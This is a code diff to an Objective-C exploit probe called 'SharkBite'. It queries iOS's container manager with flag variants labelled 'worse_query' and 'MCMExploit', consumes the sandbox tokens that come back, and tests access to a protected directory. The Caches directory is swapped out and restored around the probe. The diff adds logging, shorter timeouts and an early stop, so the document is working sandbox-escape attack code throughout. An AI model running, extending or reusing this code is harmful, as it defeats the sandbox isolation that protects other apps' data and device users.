@@ -14,7 +14,7 @@ static void SBLog(NSString *fmt, ...) {
     va_list ap; va_start(ap, fmt);
     NSString *line = [[NSString alloc] initWithFormat:fmt arguments:ap];
     va_end(ap);
-    NSLog(@"[SharkBite] %@", line);
+    os_log_with_type(OS_LOG_DEFAULT, OS_LOG_TYPE_DEFAULT, "[SharkBite] %{public}@", line);
 }
 
 static BOOL SBCanOpenDir(NSString *path, int *outErrno) {
@@ -202,47 +202,68 @@ NSDictionary *sharkbiteProbeMCMVariants(void) {
         return @{ @"ok": @NO, @"lines": lines };
     }
 
-    NSArray<NSNumber *> *parts = @[@1, @2, @3, @4, @5];
+    // Start with the known-safe combination (part 3, same flags worse_query
+    // uses), then try MCMExploit's flag and other flag variants. Every query
+    // is bounded; if one blocks we stop immediately and restore Caches.
+    NSArray<NSNumber *> *parts = @[@3];
     NSArray<NSNumber *> *flags = @[
         @0x0000008000000000ULL, // worse_query default
-        @0x0000000800000000ULL, // worse_query alt
         @0x0000008100000000ULL, // Samae MCMExploit
+        @0x0000000800000000ULL, // worse_query alt
         @0x00000080000000000ULL,
         @0x0000000000000000ULL,
     ];
     int successCount = 0;
     int tokenNullCount = 0;
     int noResultCount = 0;
+    BOOL stop = NO;
     for (NSNumber *partN in parts) {
+        if (stop) break;
         for (NSNumber *flagN in flags) {
+            if (stop) break;
             uint64_t part = partN.unsignedLongLongValue;
             uint64_t flag = flagN.unsignedLongLongValue;
+            SBLog(@"MCM try part=%llu flags=0x%llx", part, flag);
             void *q = qCreate();
-            if (!q) continue;
+            if (!q) {
+                SBLog(@"MCM qCreate returned NULL");
+                continue;
+            }
             qSetClass(q, 7);
             xpc_object_t ident = xpc_string_create(group.UTF8String);
+            if (!ident) {
+                SBLog(@"MCM xpc_string_create returned NULL");
+                qFree(q);
+                continue;
+            }
             qSetGroups(q, ident);
             qSetPart(q, part);
             qSetFlags(q, flag);
+            SBLog(@"MCM query set up, calling get_single_result");
             BOOL blocked = NO;
-            void *res = SBGetResultBounded(qGetResult, q, 3, &blocked);
+            void *res = SBGetResultBounded(qGetResult, q, 2, &blocked);
             if (blocked) {
-                NSString *line = [NSString stringWithFormat:@"part=%llu flags=0x%llx -> BLOCKED >3s", part, flag];
+                NSString *line = [NSString stringWithFormat:@"part=%llu flags=0x%llx -> BLOCKED >2s (stopped)", part, flag];
                 [lines addObject:line];
                 SBLog(@"MCM %@", line);
-                continue;
+                stop = YES;
+                break;
             }
+            SBLog(@"MCM get_single_result -> %s", res ? "result" : "NULL");
             BOOL gotToken = NO;
             BOOL accessOK = NO;
             if (res) {
                 char *tok = qCopyToken(res);
+                SBLog(@"MCM copy_sandbox_token -> %s", tok ? "token" : "NULL");
                 if (tok) {
                     int64_t handle = sConsume(tok);
                     free(tok);
+                    SBLog(@"MCM consume -> %lld", (long long)handle);
                     if (handle >= 0) {
                         gotToken = YES;
                         int e = 0;
                         accessOK = SBCanOpenDir(targetDir, &e);
+                        SBLog(@"MCM access target dir -> %d errno=%d", accessOK, e);
                         if (accessOK) successCount++;
                         if (sRelease) sRelease(handle);
                     }
@@ -263,6 +284,7 @@ NSDictionary *sharkbiteProbeMCMVariants(void) {
     }
 
     // restore Caches
+    SBLog(@"MCM probe restoring Caches");
     unlink(caches.fileSystemRepresentation);
     if (hadCaches) [fm moveItemAtPath:backup toPath:caches error:NULL];
     else [fm createDirectoryAtPath:caches withIntermediateDirectories:NO attributes:nil error:NULL];
